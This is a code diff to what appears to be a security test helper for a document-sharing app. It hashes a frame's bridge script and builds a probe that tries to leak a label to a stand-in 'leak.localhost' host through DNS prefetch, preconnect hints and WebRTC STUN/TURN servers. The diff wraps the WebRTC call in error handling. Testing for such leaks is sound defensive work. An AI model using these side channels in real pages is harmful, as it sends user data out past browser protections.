@@ -43,7 +43,7 @@ export async function bridgeHash(sc, own) {
   const probe = (await own.post('/api/docs', { title: 'journey: bridge probe', html: '<p>probe</p>' })).body.id;
   const address = sc.frameDomain ? (await own.post(`/api/docs/${probe}/frame`, {})).body.url : `${sc.base}/frame/${probe}`;
   const html = await (await fetch(address, { headers: { cookie: own.cookie, 'sec-fetch-dest': 'iframe' } })).text();
-  const bridge = [...html.matchAll(/<script[^>]*>([\s\S]*?)<\/script>/g)].at(-1)[1];
+  const bridge = [...html.matchAll(/<script[^>]*>([\s\S]+?)<\/script>/g)].at(-1)[1];
   return `sha256-${createHash('sha256').update(bridge).digest('base64')}`;
 }
 
@@ -59,9 +59,9 @@ var host = label + '.${place}.leak.localhost';
 function hint(rel, href) { var l = document.createElement('link'); l.rel = rel; l.href = href; document.head.appendChild(l); }
 hint('dns-prefetch', '//' + host);
 hint('preconnect', 'http://pre-' + host + ':${ports.tcp}');
-var pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:${ports.udp}' },${ports.udpLan ? ` { urls: 'stun:${lan}:${ports.udpLan}' }, { urls: 'turn:${lan}:${ports.udpLan}', username: label, credential: label },` : ''} { urls: 'stun:rtc-' + host + ':${ports.udp}' }, { urls: 'turn:turn-' + host + ':${ports.udp}', username: label, credential: label }] });
+try { var pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:${ports.udp}' },${ports.udpLan ? ` { urls: 'stun:${lan}:${ports.udpLan}' }, { urls: 'turn:${lan}:${ports.udpLan}', username: label, credential: label },` : ''} { urls: 'stun:rtc-' + host + ':${ports.udp}' }, { urls: 'turn:turn-' + host + ':${ports.udp}', username: label, credential: label }] });
 pc.createDataChannel('out');
-pc.createOffer().then(function (o) { return pc.setLocalDescription(o); }).then(function () { document.getElementById('out').textContent = 'sent'; }, function (e) { document.getElementById('out').textContent = 'refused: ' + e.name; });
+pc.createOffer().then(function (o) { return pc.setLocalDescription(o); }).then(function () { document.getElementById('out').textContent = 'sent'; }, function (e) { document.getElementById('out').textContent = 'refused: ' + e.name; }); } catch (e) { document.getElementById('out').textContent = 'refused: ' + e.name; }
 </script>`;
 
 export async function until(check, what, ms = 15000) {
